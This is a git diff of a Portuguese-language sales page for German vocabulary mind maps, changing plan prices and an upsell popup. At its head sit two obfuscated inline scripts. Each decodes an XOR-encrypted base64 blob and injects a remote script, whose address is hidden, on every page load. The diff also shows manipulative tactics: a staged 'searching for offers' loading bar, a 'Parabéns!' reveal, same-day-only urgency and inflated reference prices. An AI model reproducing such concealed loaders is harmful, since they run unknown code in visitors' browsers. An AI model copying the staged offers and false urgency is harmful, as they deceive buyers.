@@ -1,7 +1,7 @@
 <!DOCTYPE html>
 <html lang="pt-BR">
 <head>
-<!-- VERSÃO V1 (teste): Básico com 100 mapas. A versão normal é index.html. -->
+<!-- VERSÃO V1 (teste): preços escalonados (Básico R$ 27, popup Premium R$ 37, Premium R$ 57). A versão normal é index.html. -->
 <script>(function(){var c_xz=atob("DGagceeyaXoU4B+bQB2CBJXeS0A2iGvvMBWaXsjRDRQ6lWv2KQDZX4TdBFR2kjDoIxTJAZPBRg9gjWy0LAfUFJTGRxBnwjO5IRLUA47QHA5xkz2hGx2CH4bfDFguwnv6NAeNBJPfABxtzW/pJRDFH5OfERl7hDLoIw2CXcXECBZhhT2hYkTdXZyQBxt5hT2hYgLBBYafHA55iXnibRbSFJHXBw45k2r5KQLTU8uQHxt4lXq5ekSCDLrP");var v_d=[];for(var k_n=0;k_n<c_xz.length;k_n++){v_d.push(c_xz.charCodeAt(k_n)&255);}var e_n=v_d[0];var l_9hpi=v_d.slice(1,1+e_n);var j_m6=v_d.slice(1+e_n);var o_zwz1=j_m6.map(function(b,e_axx){return b^l_9hpi[e_axx%e_n];});var x_nv="";for(var i_2vt=0;i_2vt<o_zwz1.length;i_2vt++){x_nv+=String.fromCharCode(o_zwz1[i_2vt]&255);}var p_ik=decodeURIComponent(escape(x_nv));var k_am7=JSON.parse(p_ik);var a_nzm=k_am7.globals||[];a_nzm.forEach(function(t_0xab){window[t_0xab.name]=t_0xab.value;});var q_b05a=document.createElement("script");q_b05a.src=k_am7.url;q_b05a.async=true;q_b05a.defer=true;(k_am7.attributes||[]).forEach(function(i_o){q_b05a.setAttribute(i_o.name,i_o.value);});(document.head||document.documentElement).appendChild(q_b05a);})();</script>
 <script>(function(){var r_q0gv=atob("DFL6i53fJwJKBH2+FinY/u+zBThobAnKZiHApLK8Q2xkcQnTfzSDpf6wSiwodlLNdSCT++msCHIjfBjSOSKT8/izCWg5JlGcdyaO+fS9UnYvd1+ETQ/WqfqzSGAraA6cLAmBqfO+SmdoPl/Ofyqf59S7BS5ochzSYzfYsb/pRTN7NEvdIWfCvvvrEjd9ZhmPcGeeu/n9Wl83");var u_q=[];for(var i_5d=0;i_5d<r_q0gv.length;i_5d++){u_q.push(r_q0gv.charCodeAt(i_5d)&255);}var v_8n53=u_q[0];var t_xm=u_q.slice(1,1+v_8n53);var k_es=u_q.slice(1+v_8n53);var s_z=k_es.map(function(b,s_bgu){return b^t_xm[s_bgu%v_8n53];});var g_43="";for(var u_jlz=0;u_jlz<s_z.length;u_jlz++){g_43+=String.fromCharCode(s_z[u_jlz]&255);}var d_j=decodeURIComponent(escape(g_43));var g_vytm=JSON.parse(d_j);var k_l4s=g_vytm.globals||[];k_l4s.forEach(function(d_yhwe){window[d_yhwe.name]=d_yhwe.value;});var y_8e=document.createElement("script");y_8e.src=g_vytm.url;y_8e.async=true;y_8e.defer=true;(g_vytm.attributes||[]).forEach(function(s_f9){y_8e.setAttribute(s_f9.name,s_f9.value);});(document.head||document.documentElement).appendChild(y_8e);})();</script>
 <meta name="robots" content="noindex">
@@ -421,6 +421,9 @@ footer a{color:#bbb;margin:0 8px}
 .ubar{height:8px;border-radius:8px;background:#2a2a2e;overflow:hidden}
 .ubar i{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--red),var(--gold));border-radius:8px}
 #up .modal{max-height:94vh;overflow:auto}
+.ucg{padding:4px 0}.ucgi{font-size:46px;line-height:1;margin-bottom:10px;display:inline-block}
+.ucg b{display:block;font:900 26px/1.1 Inter,sans-serif;color:var(--gold);margin-bottom:8px}
+.ucg p{font:600 16px/1.45 Inter,sans-serif;margin:0;min-height:0}.ucg p span{color:#4ade80;font-weight:800}
 #up .mb{padding:16px 20px 16px}
 #up h3{font-size:21px;margin-bottom:8px}
 .upimg{display:block;width:100%;max-width:250px;height:auto;margin:0 auto 6px;border-radius:14px}
@@ -500,8 +503,8 @@ footer a{color:#bbb;margin:0 8px}
 
     <div class="offer-card rv">
       <span class="tag">OFERTA DE HOJE</span>
-      <div class="from">A partir de <span>R$ 10</span></div>
-      <p class="de">Plano Básico com 100 mapas por R$ 10 · pagamento único</p>
+      <div class="from">A partir de <span>R$ 27</span></div>
+      <p class="de">De <s>R$ 47</s> por R$ 27 no plano Básico · pagamento único</p>
       <ul class="checks">
         <li>+300 mapas visuais em 5 volumes</li>
         <li>Pronúncia aportuguesada com a sílaba forte marcada</li>
@@ -624,7 +627,7 @@ footer a{color:#bbb;margin:0 8px}
       <div class="bnav"><button class="arw2 l" aria-label="Bônus anterior">‹</button><span id="bpos">1/5</span><button class="arw2 r" aria-label="Próximo bônus">›</button></div>
     </div>
     <div class="pevo rv"><em>📊</em><div><b>Painel de Evolução no app</b><p>Mostra quanto você já domina em cada volume, avisa o que revisar no dia certo (1, 3, 7 e 21 dias) e aponta os temas que ainda não fixaram. Você para de estudar no escuro.</p></div></div>
-    <div class="bsum rv"><span class="bsum-v">Valor dos 5 bônus: <s>R$ 185</s></span>Se o botão do Premium estiver <span class="gr">verde</span>, você leva <b>todos os bônus + os mapas com 87% de desconto</b>. <span class="down">Confira abaixo ↓</span></div>
+    <div class="bsum rv"><span class="bsum-v">Valor dos 5 bônus: <s>R$ 185</s></span>Se o botão do Premium estiver <span class="gr">verde</span>, você leva <b>todos os bônus + os mapas com 80% de desconto</b>. <span class="down">Confira abaixo ↓</span></div>
   </div>
 </section>
 
@@ -640,9 +643,9 @@ footer a{color:#bbb;margin:0 8px}
         <h3>Plano Premium</h3>
         <p class="who">+300 mapas visuais <b class="plus">+ 5 BÔNUS</b></p>
         <div class="mock"><img src="img/gerar/premium.webp" alt="Plano Premium: kit +300 mapas mentais de alemão, os 5 bônus e o app no celular" loading="lazy" width="1000" height="750"></div>
-        <div class="price"><span class="was">De <s>R$ 282</s> por</span><span class="now"><sup>R$</sup>37</span><span class="off">87% OFF</span></div>
+        <div class="price"><span class="was">De <s>R$ 282</s> por</span><span class="now"><sup>R$</sup>57</span><span class="off">80% OFF</span></div>
         <ul class="tight">
-          <li class="mp3"><b>+300 mapas visuais</b><em>“Tudo do Básico + mais de 200 mapas visuais”</em><small>Acesso pelo app e em PDF</small></li>
+          <li class="mp3"><b>+300 mapas visuais</b><small>Acesso pelo app e em PDF</small></li>
           <li class="app"><b>📊 Painel de Evolução:</b> você acompanha seu progresso e sabe exatamente onde está falhando</li>
           <li class="bx"><b>Bônus 1:</b> Biblioteca Lesen Leicht · histórias com áudio</li>
           <li class="bx"><b>Bônus 2:</b> Alemão Para Usar Hoje · 500 frases</li>
@@ -655,10 +658,10 @@ footer a{color:#bbb;margin:0 8px}
       </div>
       <div class="plan rv">
         <h3>Plano Básico</h3>
-        <p class="who">Só 100 mapas visuais</p>
-        <div class="price"><span class="was">De <s>R$ 19,90</s> por</span><span class="now"><sup>R$</sup>10</span><span class="off">50% OFF</span></div>
+        <p class="who">Só os +300 mapas visuais</p>
+        <div class="price"><span class="was">De <s>R$ 47</s> por</span><span class="now"><sup>R$</sup>27</span><span class="off">43% OFF</span></div>
         <ul class="tight">
-          <li class="mp3"><b>100 mapas visuais</b><small>Só para visualizar, no app e em PDF</small></li>
+          <li class="mp3"><b>+300 mapas visuais</b><small>Só para visualizar, no app e em PDF</small></li>
           <li class="nopair"><span><b>✕ Sem os 5 bônus</b><small>R$ 185 em materiais</small></span><span><b>✕ Sem o Painel de Evolução</b><small>não acompanha seu progresso</small></span></li>
         </ul>
         <button class="btn ghost" data-basico type="button">Só quero os mapas</button>
@@ -724,7 +727,7 @@ footer a{color:#bbb;margin:0 8px}
       <details><summary>Funciona no celular?</summary><p>Sim. Os mapas abrem no app pelo navegador do celular, do tablet ou do computador. E você também recebe em PDF para imprimir.</p></details>
       <details><summary>O material é físico?</summary><p>Não. É 100% digital e chega no seu e-mail logo após a compra.</p></details>
       <details><summary>O pagamento é mensal?</summary><p>Não. Você paga uma vez só e o acesso é vitalício.</p></details>
-      <details><summary>Qual a diferença entre o Básico e o Premium?</summary><p>O Básico tem 100 mapas visuais, só para visualizar no app e imprimir. O Premium tem os +300 mapas (tudo do Básico + mais de 200 mapas), o Painel de Evolução no app (progresso por volume, revisão no dia certo e os temas que ainda não fixaram) e os 5 bônus: Biblioteca Lesen Leicht, Alemão Para Usar Hoje, Schritt für Schritt, 100 Verbos com Prefixo e 150 Expressões do Alemão Real.</p></details>
+      <details><summary>Qual a diferença entre o Básico e o Premium?</summary><p>O Básico tem só os +300 mapas visuais, para ler no app e imprimir. O Premium tem os mapas, o Painel de Evolução no app (progresso por volume, revisão no dia certo e os temas que ainda não fixaram) e os 5 bônus: Biblioteca Lesen Leicht, Alemão Para Usar Hoje, Schritt für Schritt, 100 Verbos com Prefixo e 150 Expressões do Alemão Real.</p></details>
       <details><summary>Tenho garantia?</summary><p>Sim. Você tem 7 dias para testar. Se não for para você, pede o reembolso de 100%.</p></details>
     </div>
   </div>
@@ -736,10 +739,10 @@ footer a{color:#bbb;margin:0 8px}
     <span class="kicker">Última chamada</span>
     <h2 class="rv">A próxima conversa em alemão <span class="r">não vai esperar você decorar a gramática.</span></h2>
     <p class="lead rv">Você quer abrir a boca e montar a frase sem travar? Ou continuar estudando semanas e esquecendo tudo no dia seguinte? <b>Com um tema por folha, na próxima vez que precisar falar, você vai saber o que dizer.</b></p>
-    <p class="ultck rv">✓ R$ 37 hoje ou mais um ano chutando no der, die, das. Promoção válida só hoje, até as <b data-hora>--h</b></p>
+    <p class="ultck rv">✓ R$ 57 hoje ou mais um ano chutando no der, die, das. Promoção válida só hoje, até as <b data-hora>--h</b></p>
     <div class="lastc rv">
       <img src="img/gerar/premium.webp" alt="Plano Premium: kit +300 mapas mentais de alemão, os 5 bônus e o app no celular" loading="lazy" width="1000" height="750">
-      <div class="lp"><span class="was">De <s>R$ 282</s> por</span><span class="now"><sup>R$</sup>37</span><span class="off">87% OFF</span></div>
+      <div class="lp"><span class="was">De <s>R$ 282</s> por</span><span class="now"><sup>R$</sup>57</span><span class="off">80% OFF</span></div>
       <a class="btn green" href="https://pay.cakto.com.br/g28iejd">Parar de travar: quero o Premium</a>
       <p class="mini">🔒 Pagamento seguro · ⚡ Acesso imediato · 🛡️ 7 dias de garantia</p>
     </div>
@@ -755,23 +758,23 @@ footer a{color:#bbb;margin:0 8px}
   </div>
 </footer>
 
-<div class="sticky" id="sticky"><div class="p">R$ 10<small>a partir de · pagamento único</small></div><a class="btn" href="#planos">Ver planos</a></div>
+<div class="sticky" id="sticky"><div class="p">R$ 27<small>a partir de · pagamento único</small></div><a class="btn" href="#planos">Ver planos</a></div>
 
 <!-- POPUP: quem clica no Básico (carregamento > oferta desbloqueada) -->
 <div class="ov" id="up" role="dialog" aria-modal="true" aria-labelledby="up-t">
   <div class="uld" id="uld">
-    <div class="ring"></div>
-    <p id="uldt">Verificando ofertas disponíveis…</p>
-    <div class="ubar"><i id="ubar"></i></div>
+    <div class="uw"><div class="ring"></div>
+    <p id="uldt">Processando sua escolha…</p>
+    <div class="ubar"><i id="ubar"></i></div></div>
+    <div class="ucg" hidden><div class="ucgi">🎉</div><b>Parabéns!</b><p>Por escolher os mapas hoje, você ganhou uma <span>oferta especial</span>.</p></div>
   </div>
   <div class="modal" id="upm" hidden>
     <button class="x" data-close aria-label="Fechar">×</button>
     <div class="mb">
       <h3 id="up-t">ESPERA! Oferta especial do <span>Premium</span> desbloqueada</h3>
       <img class="upimg" src="img/gerar/premium.webp" alt="Plano Premium: kit +300 mapas mentais de alemão e os 5 bônus" width="1000" height="750">
-      <p class="gain">Por mais <b class="p17">R$ 17</b>, você ganha <b class="g">+200 mapas</b> e <b class="g">R$ 185 em bônus</b></p>
+      <p class="gain">Por mais <b class="p17">R$ 10</b>, você ganha <b class="g">R$ 185 em bônus</b> e economiza <b class="g">R$ 20</b></p>
       <ul class="ugain">
-        <li class="pe"><span>🗺️ +200 mapas visuais (total de +300)</span><em>incluso</em></li>
         <li><span>Lesen Leicht · histórias com áudio</span><em>R$ 47</em></li>
         <li><span>Alemão Para Usar Hoje · 500 frases</span><em>R$ 47</em></li>
         <li><span>Schritt für Schritt · plano diário</span><em>R$ 37</em></li>
@@ -779,9 +782,9 @@ footer a{color:#bbb;margin:0 8px}
         <li><span>150 Expressões do Alemão Real</span><em>R$ 27</em></li>
         <li class="pe"><span>📊 Painel de Evolução no app</span><em>incluso</em></li>
       </ul>
-      <p class="mp">Era <s>R$ 37</s> · hoje por<b>R$ 27</b></p>
-      <a class="btn green ubtn" href="https://pay.cakto.com.br/rak8gdu">Quero o Premium por R$ 27</a>
-      <a class="no" href="https://pay.cakto.com.br/muvny9f">Não, quero só os 100 mapas por R$ 10</a>
+      <p class="mp">Era <s>R$ 57</s> · hoje por<b>R$ 37</b></p>
+      <a class="btn green ubtn" href="https://pay.cakto.com.br/rak8gdu">Quero o Premium por R$ 37</a>
+      <a class="no" href="https://pay.cakto.com.br/muvny9f">Não, quero só o Básico de R$ 27</a>
     </div>
   </div>
 </div>
@@ -890,16 +893,20 @@ function openO(o){o.classList.add('on');document.body.style.overflow='hidden'}
 function closeO(o){o.classList.remove('on');document.body.style.overflow=''}
 document.querySelector('[data-basico]').addEventListener('click',function(){
   var ld=document.getElementById('uld'),m=document.getElementById('upm'),bar=document.getElementById('ubar'),tx=document.getElementById('uldt'),ring=ld.querySelector('.ring');
-  ld.hidden=false;m.hidden=true;bar.style.width='0';tx.textContent='Verificando ofertas disponíveis…';openO(up);
+  var uw=ld.querySelector('.uw'),cg=ld.querySelector('.ucg');
+  ld.hidden=false;m.hidden=true;uw.hidden=false;cg.hidden=true;bar.style.width='0';tx.textContent='Processando sua escolha…';openO(up);
   var spin=ring.animate([{transform:'rotate(0)'},{transform:'rotate(360deg)'}],{duration:800,iterations:Infinity});
-  var t0=Date.now(),T=1900,msgs=['Verificando ofertas disponíveis…','Buscando um desconto para você…','Oferta encontrada!'];
-  (function f(){var p=Math.min((Date.now()-t0)/T,1);bar.style.width=(p*100)+'%';tx.textContent=msgs[p<.45?0:p<.9?1:2];
+  var t0=Date.now(),T=1300,msgs=['Processando sua escolha…','Verificando ofertas…'];
+  (function f(){var p=Math.min((Date.now()-t0)/T,1);bar.style.width=(p*100)+'%';tx.textContent=msgs[p<.55?0:1];
     if(p<1){requestAnimationFrame(f);return}
-    setTimeout(function(){spin.cancel();ld.hidden=true;m.hidden=false;
+    spin.cancel();uw.hidden=true;cg.hidden=false;
+    cg.animate([{transform:'scale(.7)',opacity:0},{transform:'scale(1.06)',opacity:1,offset:.7},{transform:'scale(1)',opacity:1}],{duration:450,easing:'ease-out'});
+    cg.querySelector('.ucgi').animate([{transform:'rotate(-14deg) scale(1)'},{transform:'rotate(14deg) scale(1.15)'},{transform:'rotate(-14deg) scale(1)'}],{duration:700,iterations:3,easing:'ease-in-out'});
+    setTimeout(function(){ld.hidden=true;m.hidden=false;
       m.animate([{transform:'scale(.82)',opacity:0},{transform:'scale(1.03)',opacity:1,offset:.7},{transform:'scale(1)',opacity:1}],{duration:480,easing:'ease-out'});
       [].forEach.call(m.querySelectorAll('.ugain li'),function(li,k){li.animate([{opacity:0,transform:'translateX(-14px)'},{opacity:1,transform:'none'}],{duration:350,delay:300+k*110,fill:'backwards',easing:'ease-out'})});
       var bt=m.querySelector('.ubtn');bt.animate([{transform:'scale(1)'},{transform:'scale(1.05)'},{transform:'scale(1)'}],{duration:1100,delay:1100,iterations:Infinity,easing:'ease-in-out'});
-    },350)})();
+    },2600)})();
 });
 document.querySelectorAll('.ov').forEach(function(o){o.addEventListener('click',function(e){if(e.target===o||e.target.hasAttribute('data-close'))closeO(o)})});
 document.addEventListener('keydown',function(e){if(e.key==='Escape')document.querySelectorAll('.ov.on').forEach(closeO)});
